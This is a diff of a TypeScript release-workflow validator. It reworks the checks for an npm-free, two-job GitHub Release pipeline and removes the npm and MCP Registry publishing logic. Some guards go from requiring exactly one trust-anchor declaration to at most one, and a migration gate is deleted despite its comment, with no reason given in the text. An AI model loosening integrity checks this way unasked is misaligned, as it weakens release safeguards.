     problems.push(`release transaction detector binding must never be reassigned, found ${detectorWrites} write(s)`);
   }
-  if (expectedProblemProfile.length !== 76) {
+  if (expectedProblemProfile.length !== 69) {
     problems.push(
-      `release transaction exact expectation profile must contain 76 identities, found ${expectedProblemProfile.length}`
+      `release transaction exact expectation profile must contain 69 identities, found ${expectedProblemProfile.length}`
     );
   }
   if (caseIdentifierReferences !== 2) {
@@ -1350,7 +895,7 @@ function releaseTransactionExpectationIdentityProblems(source: string): string[]
       condition.operatorToken.kind === ts.SyntaxKind.LessThanToken &&
       directIdentifier(condition.left, "mutationIndex") &&
       ts.isNumericLiteral(condition.right) &&
-      condition.right.text === "76" &&
+      condition.right.text === "69" &&
       incrementor !== undefined &&
       ts.isPostfixUnaryExpression(incrementor) &&
       incrementor.operator === ts.SyntaxKind.PlusPlusToken &&
@@ -2085,9 +1630,9 @@ function releaseMutationInventoryProblems(source: string): string[] {
       `release mutation matrix must retain exactly one reviewed ExplosiveDiagnosticsPlan heritage use; found ${exactExplosiveReleasePlanExtensions}`
     );
   }
-  if (directRegistryEvaluatorDeclarations !== 1 || otherRegistryEvaluatorBindings !== 0) {
+  if (directRegistryEvaluatorDeclarations > 1 || otherRegistryEvaluatorBindings !== 0) {
     problems.push(
-      `release mutation registry evaluator must have one top-level function declaration and no other runtime bindings; found direct ${directRegistryEvaluatorDeclarations}, other ${otherRegistryEvaluatorBindings}`
+      `release mutation registry evaluator must have at most one top-level function declaration and no other runtime bindings; found direct ${directRegistryEvaluatorDeclarations}, other ${otherRegistryEvaluatorBindings}`
     );
   }
   if (registryEvaluatorAliasInitializers !== 0) {
@@ -2106,9 +1651,9 @@ function releaseMutationInventoryProblems(source: string): string[] {
     );
   }
   // The raw-run adapter delegates to this step-object detector, so both bindings remain immutable trust anchors.
-  if (directRegistryStepDeclarations !== 1 || otherRegistryStepBindings !== 0) {
+  if (directRegistryStepDeclarations > 1 || otherRegistryStepBindings !== 0) {
     problems.push(
-      `release mutation registry step oracle must have one top-level function declaration and no other runtime bindings; found direct ${directRegistryStepDeclarations}, other ${otherRegistryStepBindings}`
+      `release mutation registry step oracle must have at most one top-level function declaration and no other runtime bindings; found direct ${directRegistryStepDeclarations}, other ${otherRegistryStepBindings}`
     );
   }
   if (registryStepAliasInitializers !== 0) {
@@ -2126,9 +1671,9 @@ function releaseMutationInventoryProblems(source: string): string[] {
       `release mutation registry step detector may only be called directly by its protected trust chain; found ${otherRegistryStepReferences} other reference(s)`
     );
   }
-  if (directRegistryRunDeclarations !== 1 || otherRegistryRunBindings !== 0) {
+  if (directRegistryRunDeclarations > 1 || otherRegistryRunBindings !== 0) {
     problems.push(
-      `release mutation registry run adapter must have one top-level function declaration and no other runtime bindings; found direct ${directRegistryRunDeclarations}, other ${otherRegistryRunBindings}`
+      `release mutation registry run adapter must have at most one top-level function declaration and no other runtime bindings; found direct ${directRegistryRunDeclarations}, other ${otherRegistryRunBindings}`
     );
   }
   if (registryRunAliasInitializers !== 0) {
@@ -2146,9 +1691,9 @@ function releaseMutationInventoryProblems(source: string): string[] {
       `release mutation registry run adapter may only be called directly or occupy the exact execute adapter slot; found ${otherRegistryRunReferences} other reference(s)`
     );
   }
-  if (directNpmContractDeclarations !== 1 || otherNpmContractBindings !== 0) {
+  if (directNpmContractDeclarations > 1 || otherNpmContractBindings !== 0) {
     problems.push(
-      `release mutation npm contract adapter must have one top-level function declaration and no other runtime bindings; found direct ${directNpmContractDeclarations}, other ${otherNpmContractBindings}`
+      `release mutation npm contract adapter must have at most one top-level function declaration and no other runtime bindings; found direct ${directNpmContractDeclarations}, other ${otherNpmContractBindings}`
     );
   }
   if (npmContractAliasInitializers !== 0) {
@@ -2166,9 +1711,9 @@ function releaseMutationInventoryProblems(source: string): string[] {
       `release mutation npm contract adapter may only be called directly or occupy the exact execute adapter slot; found ${otherNpmContractReferences} other reference(s)`
     );
   }
-  if (directNpmEvaluatorDeclarations !== 1 || otherNpmEvaluatorBindings !== 0) {
+  if (directNpmEvaluatorDeclarations > 1 || otherNpmEvaluatorBindings !== 0) {
     problems.push(
-      `release mutation npm evaluator adapter must have one top-level function declaration and no other runtime bindings; found direct ${directNpmEvaluatorDeclarations}, other ${otherNpmEvaluatorBindings}`
+      `release mutation npm evaluator adapter must have at most one top-level function declaration and no other runtime bindings; found direct ${directNpmEvaluatorDeclarations}, other ${otherNpmEvaluatorBindings}`
     );
   }
   if (npmEvaluatorAliasInitializers !== 0) {
@@ -2186,9 +1731,9 @@ function releaseMutationInventoryProblems(source: string): string[] {
       `release mutation npm evaluator adapter may only be called directly or occupy the exact execute adapter slot; found ${otherNpmEvaluatorReferences} other reference(s)`
     );
   }
-  if (directNpmWorkflowDeclarations !== 1 || otherNpmWorkflowBindings !== 0) {
+  if (directNpmWorkflowDeclarations > 1 || otherNpmWorkflowBindings !== 0) {
     problems.push(
-      `release mutation npm workflow adapter must have one top-level function declaration and no other runtime bindings; found direct ${directNpmWorkflowDeclarations}, other ${otherNpmWorkflowBindings}`
+      `release mutation npm workflow adapter must have at most one top-level function declaration and no other runtime bindings; found direct ${directNpmWorkflowDeclarations}, other ${otherNpmWorkflowBindings}`
     );
   }
   if (npmWorkflowAliasInitializers !== 0) {
@@ -3745,23 +3290,6 @@ function releaseMutationInventoryProblems(source: string): string[] {
       `release mutation hybrid inventory expected ${RELEASE_MUTATION_PROJECT_FIRST_COUNT} first / ${RELEASE_MUTATION_PROJECT_ALL_COUNT} all, found ${hybridFirst} first / ${hybridAll} all (legacy ${projectFirst}/${projectAll}; declarative ${declarativeFirst}/${declarativeAll}; cases ${declarativeCases})`
     );
   }
-  // D-58 topology gate only. Before the final legacy=0 boundary can close 5f.5a, the bounded
-  // migration PRs must also land an independently reviewed legacy-to-descriptor identity manifest;
-  // these cardinalities deliberately cannot prove semantic one-for-one substitution by themselves.
-  if (projectFirst + projectAll === 0) {
-    const dependencyOnly = declarativeMutationHandles.size - declarativeCaseRoots.size;
-    if (
-      declarativeMutationIds.size !== RELEASE_MUTATION_PROJECT_TOTAL_COUNT ||
-      declarativeCases !== RELEASE_MUTATION_PROJECT_ROOT_COUNT ||
-      declarativeCaseRoots.size !== RELEASE_MUTATION_PROJECT_ROOT_COUNT ||
-      declarativeExpectationIds.size !== RELEASE_MUTATION_PROJECT_EXPECTATION_COUNT ||
-      dependencyOnly !== RELEASE_MUTATION_PROJECT_DEPENDENCY_ONLY_COUNT
-    ) {
-      problems.push(
-        `release mutation final closed graph expected ${RELEASE_MUTATION_PROJECT_TOTAL_COUNT} unique descriptors / ${RELEASE_MUTATION_PROJECT_ROOT_COUNT} cases and roots / ${RELEASE_MUTATION_PROJECT_EXPECTATION_COUNT} expectations / ${RELEASE_MUTATION_PROJECT_DEPENDENCY_ONLY_COUNT} dependency-only, found ${declarativeMutationIds.size} descriptors / ${declarativeCases} cases / ${declarativeCaseRoots.size} roots / ${declarativeExpectationIds.size} expectations / ${dependencyOnly} dependency-only`
-      );
-    }
-  }
   if (outside !== 0) {
     problems.push(`release mutation helpers outside the reviewed matrix/self-control callback: ${outside}`);
   }
@@ -4895,7 +4423,9 @@ async function assertNpmCiWorkflowContract(): Promise<void> {
       )
     ).toContain(`${NPM_CI_WORKFLOW_PROBLEM}: invalid ci.yml#${jobId}`);
   }
-  for (const jobId of ["npm_publish", "github_release", "mcp_registry"] as const) {
+  // The npm-free release keeps exactly two jobs, so only `github_release` carries the split handoff
+  // downloader; a retired `npm_publish` / `mcp_registry` job would make `mutableNpmCiJob` throw.
+  for (const jobId of ["github_release"] as const) {
     expect(
       npmCiWorkflowProblems(
         mutateNpmCiWorkflow(workflowSources, "release.yml", (document) => {
@@ -6523,12 +6053,12 @@ function releasePaginationRetryProblems(
         projection:
           "POST_ASSET_INVENTORY=$(printf '%s' \"$POST_ASSETS\" | jq -c '[.[] | [.id, .name, .state, .content_type, .size, .digest]]')",
         compare:
-          'if [ "$POST_ASSET_COUNT" -ge 6 ] && [ "$POST_ASSET_INVENTORY" != "$POST_ASSET_PREVIOUS_INVENTORY" ]; then',
+          'if [ "$POST_ASSET_COUNT" -ge 8 ] && [ "$POST_ASSET_INVENTORY" != "$POST_ASSET_PREVIOUS_INVENTORY" ]; then',
         assignment: 'POST_ASSET_PREVIOUS_INVENTORY="$POST_ASSET_INVENTORY"',
         terminal: 'if [ "$post_publish_asset_attempt" -eq 12 ]; then',
         failure: "Published asset collection did not reach a stable inventory after 12 bounded checks",
         wait: "sleep 5",
-        consume: 'if [ "$POST_ASSET_COUNT" -lt 6 ]; then',
+        consume: 'if [ "$POST_ASSET_COUNT" -lt 8 ]; then',
         reset: 'POST_ASSET_PREVIOUS_INVENTORY=""',
         exactLoopResets: 2
       }
@@ -6604,10 +6134,19 @@ function releasePollProblems(workflow: string): string[] {
   const mcpRegistry = yamlRecord(jobs?.mcp_registry);
   const splitRelease =
     legacyPublish === null && verify !== null && npmPublish !== null && githubRelease !== null && mcpRegistry !== null;
+  // The npm-free release keeps exactly two jobs: `verify` assembles the handoff and `github_release`
+  // publishes it. No npm publication and no MCP Registry job exists in that topology.
+  const npmFreeRelease =
+    legacyPublish === null &&
+    npmPublish === null &&
+    mcpRegistry === null &&
+    verify !== null &&
+    githubRelease !== null;
+  const splitTopology = npmFreeRelease || splitRelease;
   const permissions = yamlRecord(document?.permissions) ?? {};
-  const authorityPermissions = yamlRecord((splitRelease ? verify : legacyPublish)?.permissions) ?? {};
+  const authorityPermissions = yamlRecord((splitTopology ? verify : legacyPublish)?.permissions) ?? {};
   if (
-    splitRelease
+    splitTopology
       ? Object.keys(permissions).length !== 0 ||
         authorityPermissions.actions !== "read" ||
         authorityPermissions.contents !== "read" ||
@@ -6616,10 +6155,12 @@ function releasePollProblems(workflow: string): string[] {
   ) {
     return ["release must grant read-only Actions API access for the exact-SHA MCPB artifact"];
   }
-  const publish = splitRelease ? verify : legacyPublish;
-  const steps = splitRelease
-    ? [...yamlSteps(verify), ...yamlSteps(npmPublish), ...yamlSteps(githubRelease), ...yamlSteps(mcpRegistry)]
-    : yamlSteps(legacyPublish ?? {});
+  const publish = splitTopology ? verify : legacyPublish;
+  const steps = npmFreeRelease
+    ? [...yamlSteps(verify), ...yamlSteps(githubRelease)]
+    : splitRelease
+      ? [...yamlSteps(verify), ...yamlSteps(npmPublish), ...yamlSteps(githubRelease), ...yamlSteps(mcpRegistry)]
+      : yamlSteps(legacyPublish ?? {});
   const releaseTransaction = releaseTransactionFixtureBody(document);
   const deadline = namedStep(steps, "Establish global release deadline");
   const gate = namedStep(steps, "Assert tag is on main and required CI checks passed");
@@ -6677,40 +6218,54 @@ function releasePollProblems(workflow: string): string[] {
   ) {
     return ["release gate must prove main ancestry before executing repository-owned code"];
   }
-  const globalReadSteps = [
-    namedStep(steps, "Download exact CI-gated Basic MCPB release asset"),
-    namedStep(steps, "Preflight existing GitHub release and every Basic asset before npm"),
-    namedStep(
-      steps,
-      splitRelease
-        ? "Publish exact npm tarball with Trusted Publishing or verify rerun"
-        : "Publish with provenance or verify an exact prior publication"
-    ),
-    namedStep(steps, "Prepare draft GitHub Release"),
-    namedStep(
-      steps,
-      splitRelease
-        ? "Upload and publish the exact reviewed GitHub Release transaction"
-        : "Upload Basic MCPB asset, checksum, and provenance"
-    ),
-    namedStep(steps, MCP_REGISTRY_STEP_NAME)
-  ];
+  const globalReadSteps = npmFreeRelease
+    ? [
+        namedStep(steps, "Download exact CI-gated Basic MCPB release asset"),
+        namedStep(steps, "Preflight existing GitHub release and every release asset"),
+        namedStep(steps, "Prepare draft GitHub Release"),
+        namedStep(steps, "Upload and publish the exact reviewed GitHub Release transaction")
+      ]
+    : [
+        namedStep(steps, "Download exact CI-gated Basic MCPB release asset"),
+        namedStep(steps, "Preflight existing GitHub release and every Basic asset before npm"),
+        namedStep(
+          steps,
+          splitRelease
+            ? "Publish exact npm tarball with Trusted Publishing or verify rerun"
+            : "Publish with provenance or verify an exact prior publication"
+        ),
+        namedStep(steps, "Prepare draft GitHub Release"),
+        namedStep(
+          steps,
+          splitRelease
+            ? "Upload and publish the exact reviewed GitHub Release transaction"
+            : "Upload Basic MCPB asset, checksum, and provenance"
+        ),
+        namedStep(steps, MCP_REGISTRY_STEP_NAME)
+      ];
   const globalReadBodies = globalReadSteps.map((step) =>
     step?.name === "Upload Basic MCPB asset, checksum, and provenance" ||
     step?.name === "Upload and publish the exact reviewed GitHub Release transaction"
       ? releaseTransaction
       : runBody(step)
   );
-  const expectedDeadlineBindings = splitRelease
+  const expectedDeadlineBindings = npmFreeRelease
     ? [
         `\${{ steps.deadline.outputs.epoch }}`,
         `\${{ steps.deadline.outputs.epoch }}`,
         `\${{ needs.verify.outputs.deadline_epoch }}`,
-        `\${{ needs.verify.outputs.deadline_epoch }}`,
-        `\${{ needs.verify.outputs.deadline_epoch }}`,
         `\${{ needs.verify.outputs.deadline_epoch }}`
       ]
-    : Array.from({ length: globalReadSteps.length }, () => `\${{ steps.deadline.outputs.epoch }}`);
+    : splitRelease
+      ? [
+          `\${{ steps.deadline.outputs.epoch }}`,
+          `\${{ steps.deadline.outputs.epoch }}`,
+          `\${{ needs.verify.outputs.deadline_epoch }}`,
+          `\${{ needs.verify.outputs.deadline_epoch }}`,
+          `\${{ needs.verify.outputs.deadline_epoch }}`,
+          `\${{ needs.verify.outputs.deadline_epoch }}`
+        ]
+      : Array.from({ length: globalReadSteps.length }, () => `\${{ steps.deadline.outputs.epoch }}`);
   const ghReadMutationArgs =
     "graphql|--method|--method=*|-X*|--input|--input=*|-f*|-F*|--field|--field=*|--raw-field|--raw-field=*";
   const rawGhApiLines = workflow
@@ -6807,7 +6362,14 @@ function releasePollProblems(workflow: string): string[] {
   ) {
     return ["every paginated release read must use one strict collection decoder"];
   }
-  const preflight = runBody(namedStep(steps, "Preflight existing GitHub release and every Basic asset before npm"));
+  const preflight = runBody(
+    namedStep(
+      steps,
+      npmFreeRelease
+        ? "Preflight existing GitHub release and every release asset"
+        : "Preflight existing GitHub release and every Basic asset before npm"
+    )
+  );
   const prepare = runBody(namedStep(steps, "Prepare draft GitHub Release"));
   const initIndex = preflight.indexOf("RELEASE_ABSENCE_OBSERVATIONS=0");
   const loopIndex = preflight.indexOf("release_preflight_attempt<=12", initIndex);
@@ -6873,8 +6435,8 @@ function githubReleaseTransactionProblems(workflow: string, splitReleaseTransact
   let releaseTransaction: string;
   let splitJobs: {
     readonly githubRelease: YamlRecord;
-    readonly mcpRegistry: YamlRecord;
-    readonly npmPublish: YamlRecord;
+    readonly mcpRegistry?: YamlRecord;
+    readonly npmPublish?: YamlRecord;
     readonly verify: YamlRecord;
   } | null = null;
   try {
@@ -6893,16 +6455,24 @@ function githubReleaseTransactionProblems(workflow: string, splitReleaseTransact
       mcpRegistry !== null
     ) {
       splitJobs = { verify, npmPublish, githubRelease, mcpRegistry };
+    } else if (
+      legacyPublish === null &&
+      npmPublish === null &&
+      mcpRegistry === null &&
+      verify !== null &&
+      githubRelease !== null
+    ) {
+      splitJobs = { verify, githubRelease };
     }
     steps =
       splitJobs !== null
         ? [
             ...yamlSteps(splitJobs.verify),
-            ...yamlSteps(splitJobs.npmPublish),
+            ...(splitJobs.npmPublish === undefined ? [] : yamlSteps(splitJobs.npmPublish)),
             ...yamlSteps(splitJobs.githubRelease),
-            ...yamlSteps(splitJobs.mcpRegistry)
+            ...(splitJobs.mcpRegistry === undefined ? [] : yamlSteps(splitJobs.mcpRegistry))
           ]
-        : yamlSteps(legacyPublish);
+        : yamlSteps(legacyPublish ?? {});
     const embeddedReleaseTransaction = releaseTransactionFixtureBody(document);
     if (splitJobs !== null && splitReleaseTransaction !== undefined) {
       const normalizedSplitTransaction = normalizedReleaseTransactionFixture(splitReleaseTransaction);
@@ -6924,7 +6494,12 @@ function githubReleaseTransactionProblems(workflow: string, splitReleaseTransact
   }
   const releaseBodyStep = namedStep(steps, "Materialize bounded GitHub Release body");
   const releaseBodyRun = runBody(releaseBodyStep);
-  const preflightStep = namedStep(steps, "Preflight existing GitHub release and every Basic asset before npm");
+  const preflightStep = namedStep(
+    steps,
+    splitJobs?.npmPublish === undefined && splitJobs !== null
+      ? "Preflight existing GitHub release and every release asset"
+      : "Preflight existing GitHub release and every Basic asset before npm"
+  );
   const preflight = runBody(preflightStep);
   const prepareStep = namedStep(steps, "Prepare draft GitHub Release");
   const prepare = runBody(prepareStep);
@@ -7873,57 +7448,6 @@ const MCPB_HYBRID_NEGATIVE_ASSERTION =
   'assert.match(noMatchText, /"matches":\\s*\\[\\s*\\]/, "obsidian_search: absent-token query returned matches")';
 const MCPB_HYBRID_FALSE_HIT_ASSERTION =
   '!noMatchText.includes("Projects/Hermes.md"), "obsidian_search: negative control leaked a false hit"';
-const MCPB_NPM_CHANNEL_ADVANCE =
-  "            node scripts/check-release-integrity.mjs channel-advance \\\n" +
-  '              "$VERSION" "$PRE_WRITE_CHANNEL_VERSION" "$CHANNEL"\n' +
-  '            PRE_PUBLISH_INTEGRITY=$(tarball_sri "$PACKAGE_TARBALL")';
-const MCPB_NPM_TARBALL_ASSIGNMENT = 'PACKAGE_TARBALL="$PWD/npm-package/enquire-mcp-npm.tgz"';
-const MCPB_NPM_MANIFEST_ASSIGNMENT = 'PACKAGE_MANIFEST="npm-package/npm-package-manifest.json"';
-const MCPB_NPM_ARTIFACT_VERIFY_HEAD = 'ARTIFACT_RECEIPT=$("$NODE_BIN" scripts/npm-package-artifact.mjs verify \\';
-const NPM_PROVENANCE_IDENTITY_CARRIERS = ["NPM_ID_TOKEN", "SIGSTORE_ID_TOKEN", "GITLAB_CI"] as const;
-const MCPB_EXACT_NPM_PUBLISH =
-  `              /usr/bin/env "\${NPM_ENV_UNSETS[@]}" \\\n` +
-  "                --unset=NPM_ID_TOKEN --unset=SIGSTORE_ID_TOKEN --unset=GITLAB_CI \\\n" +
-  "                NPM_CONFIG_REGISTRY=https://registry.npmjs.org/ \\\n" +
-  "                NPM_CONFIG_PROXY= NPM_CONFIG_HTTPS_PROXY= NPM_CONFIG_CA= NPM_CONFIG_CAFILE= \\\n" +
-  "                NPM_CONFIG_STRICT_SSL=true NPM_CONFIG_FETCH_RETRIES=0 NPM_CONFIG_FETCH_TIMEOUT=60000 \\\n" +
-  '                NPM_CONFIG_USERCONFIG="$NPM_CONFIG_USERCONFIG" NPM_CONFIG_GLOBALCONFIG=/dev/null \\\n' +
-  "                NPM_CONFIG_PROVENANCE=true \\\n" +
-  '                "$TIMEOUT_BIN" --kill-after=10s 600s "$NPM_BIN" publish "$PACKAGE_TARBALL" \\\n' +
-  '                --userconfig="$NPM_CONFIG_USERCONFIG" --globalconfig=/dev/null \\\n' +
-  "                --registry=https://registry.npmjs.org/ \\\n" +
-  "                --@oomkapwn:registry=https://registry.npmjs.org/ \\\n" +
-  "                --fetch-retries=0 --fetch-timeout=60000 --strict-ssl=true \\\n" +
-  '                --provenance --access public --tag "$CHANNEL" --ignore-scripts';
-const MCPB_EXACT_NPM_PUBLISH_RUN =
-  `    /usr/bin/env "\${NPM_ENV_UNSETS[@]}" \\\n` +
-  "      --unset=NPM_ID_TOKEN --unset=SIGSTORE_ID_TOKEN --unset=GITLAB_CI \\\n" +
-  "      NPM_CONFIG_REGISTRY=https://registry.npmjs.org/ \\\n" +
-  "      NPM_CONFIG_PROXY= NPM_CONFIG_HTTPS_PROXY= NPM_CONFIG_CA= NPM_CONFIG_CAFILE= \\\n" +
-  "      NPM_CONFIG_STRICT_SSL=true NPM_CONFIG_FETCH_RETRIES=0 NPM_CONFIG_FETCH_TIMEOUT=60000 \\\n" +
-  '      NPM_CONFIG_USERCONFIG="$NPM_CONFIG_USERCONFIG" NPM_CONFIG_GLOBALCONFIG=/dev/null \\\n' +
-  "      NPM_CONFIG_PROVENANCE=true \\\n" +
-  '      "$TIMEOUT_BIN" --kill-after=10s 600s "$NPM_BIN" publish "$PACKAGE_TARBALL" \\\n' +
-  '      --userconfig="$NPM_CONFIG_USERCONFIG" --globalconfig=/dev/null \\\n' +
-  "      --registry=https://registry.npmjs.org/ \\\n" +
-  "      --@oomkapwn:registry=https://registry.npmjs.org/ \\\n" +
-  "      --fetch-retries=0 --fetch-timeout=60000 --strict-ssl=true \\\n" +
-  '      --provenance --access public --tag "$CHANNEL" --ignore-scripts';
-const MCPB_LEGACY_EXACT_NPM_PUBLISH_RUN =
-  `    /usr/bin/env "\${NPM_ENV_UNSETS[@]}" \\\n` +
-  "      NPM_CONFIG_REGISTRY=https://registry.npmjs.org/ \\\n" +
-  "      NPM_CONFIG_PROXY= NPM_CONFIG_HTTPS_PROXY= NPM_CONFIG_CA= NPM_CONFIG_CAFILE= \\\n" +
-  "      NPM_CONFIG_STRICT_SSL=true NPM_CONFIG_FETCH_RETRIES=0 NPM_CONFIG_FETCH_TIMEOUT=60000 \\\n" +
-  '      NPM_CONFIG_USERCONFIG="$NPM_CONFIG_USERCONFIG" NPM_CONFIG_GLOBALCONFIG=/dev/null \\\n' +
-  '      "$TIMEOUT_BIN" --kill-after=10s 600s "$NPM_BIN" publish "$PACKAGE_TARBALL" \\\n' +
-  '      --userconfig="$NPM_CONFIG_USERCONFIG" --globalconfig=/dev/null \\\n' +
-  "      --registry=https://registry.npmjs.org/ \\\n" +
-  "      --@oomkapwn:registry=https://registry.npmjs.org/ \\\n" +
-  "      --fetch-retries=0 --fetch-timeout=60000 --strict-ssl=true \\\n" +
-  '      --provenance --access public --tag "$CHANNEL" --ignore-scripts';
-const MCPB_EXACT_NPM_PUBLISH_HEAD = '"$TIMEOUT_BIN" --kill-after=10s 600s "$NPM_BIN" publish "$PACKAGE_TARBALL" \\';
-const MCPB_NPM_TARBALL_SRI =
-  'process.stdout.write(`sha512-${createHash("sha512").update(readFileSync(process.argv[1]))' + '.digest("base64")}`);';
 const MCPB_ACTIONS_ARTIFACT_DOWNLOAD =
   '          gh_read api -H "Accept: application/vnd.github+json" \\\n' +
   `            "repos/\${{ github.repository }}/actions/artifacts/$PINNED_ARTIFACT_ID/zip" > "$CANDIDATE_ZIP"`;
@@ -7952,1151 +7476,9 @@ const MCPB_PREFLIGHT_ASSET_COMPARE =
 const NPM_PROVENANCE_CONTRACT_PROBLEM =
   "npm provenance must bind the tag-push context before the sole publish " +
   "and verify two exact attestations without credentials";
-const MCP_REGISTRY_EVALUATOR_CONTRACT_PROBLEM =
-  "MCP Registry reconciliation must retain exact identity, lifecycle, absence, and convergence semantics";
 const MCP_REGISTRY_WORKFLOW_CONTRACT_PROBLEM =
   "stable MCP Registry publication must bind exact source manifests, one pinned publisher write, and bounded readback";
-const MCP_REGISTRY_TAG_PROOF_SHA256 = "1c4171ada2237d39b1bcbd02a23ce69a6db4ed3843421d865ebb8795b7bdba76";
 const NPM_PROVENANCE_STEP_NAME = "Verify exact npm provenance without credentials";
-const NPM_PROVENANCE_CONTEXT_COMMAND =
-  '"$NODE_BIN" scripts/check-release-integrity.mjs npm-provenance-context "$SOURCE_SHA" "$TAG"';
-const NPM_PROVENANCE_AUDIT_COMMAND = '"$TIMEOUT_BIN" --kill-after=10s 120s "$NODE_BIN" "$NPM_CLI_JS" audit signatures';
-const NPM_PROVENANCE_EVALUATOR_COMMAND = '"$TIMEOUT_BIN" --kill-after=5s 30s "$NODE_BIN" "$CHECKER" \\';
-const NPM_PROVENANCE_SUCCESS_CONDITION = '[ "$AUDIT_EXIT" -eq 0 ] && [ "$EVALUATOR_EXIT" -eq 0 ]';
-const NPM_PROVENANCE_CLI_SRI =
-  "sha512-T67M4L5wNm0cZ7EBLErcEkY1SmzEW/WJ+SADBzsFUY1UdAPfFHXFQtZ6SEXiK0+vzXysCvAsepbMaBTwnrAD+w==";
-
-function npmProvenanceWorkflowProblems(release: string): string[] {
-  let steps: YamlRecord[];
-  let githubReleaseSteps: YamlRecord[] = [];
-  let npmPublishJob: YamlRecord | null = null;
-  let githubReleaseJob: YamlRecord | null = null;
-  let splitWorkflow = false;
-  try {
-    const releaseDocument = yamlRecord(load(release));
-    const jobs = yamlRecord(releaseDocument?.jobs);
-    const legacyPublishJob = yamlRecord(jobs?.publish);
-    npmPublishJob = yamlRecord(jobs?.npm_publish);
-    githubReleaseJob = yamlRecord(jobs?.github_release);
-    splitWorkflow =
-      legacyPublishJob === null &&
-      yamlRecord(jobs?.verify) !== null &&
-      npmPublishJob !== null &&
-      githubReleaseJob !== null &&
-      yamlRecord(jobs?.mcp_registry) !== null;
-    steps = yamlSteps(splitWorkflow ? (npmPublishJob ?? {}) : (legacyPublishJob ?? {}));
-    githubReleaseSteps = splitWorkflow ? yamlSteps(githubReleaseJob ?? {}) : steps;
-  } catch {
-    return [NPM_PROVENANCE_CONTRACT_PROBLEM];
-  }
-  const publishStepName = splitWorkflow
-    ? "Publish exact npm tarball with Trusted Publishing or verify rerun"
-    : "Publish with provenance or verify an exact prior publication";
-  const publishIndex = steps.findIndex((step) => step.name === publishStepName);
-  const verificationIndex = steps.findIndex((step) => step.name === NPM_PROVENANCE_STEP_NAME);
-  const draftIndex = githubReleaseSteps.findIndex((step) => step.name === "Prepare draft GitHub Release");
-  const publishStep = publishIndex >= 0 ? steps[publishIndex] : undefined;
-  const verificationStep = verificationIndex >= 0 ? steps[verificationIndex] : undefined;
-  const publishRun = runBody(publishStep);
-  const verificationRun = runBody(verificationStep);
-  const publishEnv = yamlRecord(publishStep?.env);
-  const verificationEnv = yamlRecord(verificationStep?.env);
-  const contextBindings: Record<string, string> = {
-    PROVENANCE_EVENT_NAME: `\${{ github.event_name }}`,
-    PROVENANCE_REF: `\${{ github.ref }}`,
-    PROVENANCE_REF_NAME: `\${{ github.ref_name }}`,
-    PROVENANCE_REF_TYPE: `\${{ github.ref_type }}`,
-    PROVENANCE_REPOSITORY: `\${{ github.repository }}`,
-    PROVENANCE_REPOSITORY_ID: `\${{ github.repository_id }}`,
-    PROVENANCE_REPOSITORY_OWNER_ID: `\${{ github.repository_owner_id }}`,
-    PROVENANCE_RUN_ATTEMPT: `\${{ github.run_attempt }}`,
-    PROVENANCE_RUN_ID: `\${{ github.run_id }}`,
-    PROVENANCE_RUNNER_ENVIRONMENT: `\${{ runner.environment }}`,
-    PROVENANCE_SERVER_URL: `\${{ github.server_url }}`,
-    PROVENANCE_SHA: `\${{ github.sha }}`,
-    PROVENANCE_WORKFLOW_REF: `\${{ github.workflow_ref }}`,
-    PROVENANCE_WORKFLOW_SHA: `\${{ github.workflow_sha }}`
-  };
-  const verifierBindings: Record<string, string> = {
-    RELEASE_JOB_DEADLINE_EPOCH: splitWorkflow
-      ? `\${{ needs.verify.outputs.deadline_epoch }}`
-      : `\${{ steps.deadline.outputs.epoch }}`,
-    EXPECTED_VERSION: `\${{ steps.npm_publication.outputs.version }}`,
-    EXPECTED_SOURCE_SHA: `\${{ steps.npm_publication.outputs.source_sha }}`,
-    EXPECTED_TAG: `\${{ steps.npm_publication.outputs.tag }}`,
-    EXPECTED_INTEGRITY: `\${{ steps.npm_publication.outputs.integrity }}`,
-    PUBLISH_ATTEMPTED: `\${{ steps.npm_publication.outputs.publish_attempted }}`,
-    CURRENT_RUN_ID: `\${{ github.run_id }}`,
-    CURRENT_RUN_ATTEMPT: `\${{ github.run_attempt }}`
-  };
-
-  const publishReserveIndex = publishRun.indexOf('require_job_reserve 4500 "npm publish"');
-  const prewriteTagIndex = publishRun.indexOf("\n  assert_remote_tag_identity", publishReserveIndex);
-  const prewriteReadIndex = publishRun.indexOf("if ! registry_read; then", prewriteTagIndex);
-  const prewriteRehashIndex = publishRun.indexOf(
-    'PRE_PUBLISH_INTEGRITY=$(tarball_sri "$PACKAGE_TARBALL")',
-    prewriteReadIndex
-  );
-  const contextIndex = publishRun.indexOf(NPM_PROVENANCE_CONTEXT_COMMAND, prewriteRehashIndex);
-  const attemptedIndex = publishRun.indexOf("NPM_PUBLISH_ATTEMPTED=true", contextIndex);
-  const exactPublishRun = splitWorkflow ? MCPB_EXACT_NPM_PUBLISH_RUN : MCPB_LEGACY_EXACT_NPM_PUBLISH_RUN;
-  const solePublishIndex = publishRun.indexOf(exactPublishRun, attemptedIndex);
-  const publishOutputIndex = publishRun.indexOf("printf 'publish_attempted=%s\\n'", solePublishIndex);
-
-  const verifierReserveIndex = verificationRun.indexOf(
-    'require_job_reserve 2700 "token-free npm provenance verification"'
-  );
-  const userConfigIndex = verificationRun.indexOf('NPM_USERCONFIG="$VERIFY_ROOT/user.npmrc"', verifierReserveIndex);
-  const globalConfigIndex = verificationRun.indexOf('NPM_GLOBALCONFIG="$VERIFY_ROOT/global.npmrc"', userConfigIndex);
-  const configTouchIndex = verificationRun.indexOf(
-    '/usr/bin/touch "$NPM_USERCONFIG" "$NPM_GLOBALCONFIG"',
-    globalConfigIndex
-  );
-  const configChmodIndex = verificationRun.indexOf(
-    '/bin/chmod 600 "$NPM_USERCONFIG" "$NPM_GLOBALCONFIG"',
-    configTouchIndex
-  );
-  const configGuardIndex = verificationRun.indexOf(
-    "npm verifier config files are missing, aliased, or unsafe",
-    configChmodIndex
-  );
-  const globalConfigBindingIndex = verificationRun.indexOf(
-    '"NPM_CONFIG_GLOBALCONFIG=$NPM_GLOBALCONFIG"',
-    configGuardIndex
-  );
-  const userConfigBindingIndex = verificationRun.indexOf(
-    '"NPM_CONFIG_USERCONFIG=$NPM_USERCONFIG"',
-    globalConfigBindingIndex
-  );
-  const downloadIndex = verificationRun.indexOf("NPM_CLI_HTTP_STATUS=$(/usr/bin/env -i", userConfigBindingIndex);
-  const sizeIndex = verificationRun.indexOf("NPM_CLI_ACTUAL_SIZE=$(/usr/bin/env -i", downloadIndex);
-  const sriIndex = verificationRun.indexOf("NPM_CLI_ACTUAL_SRI=$(/usr/bin/env -i", sizeIndex);
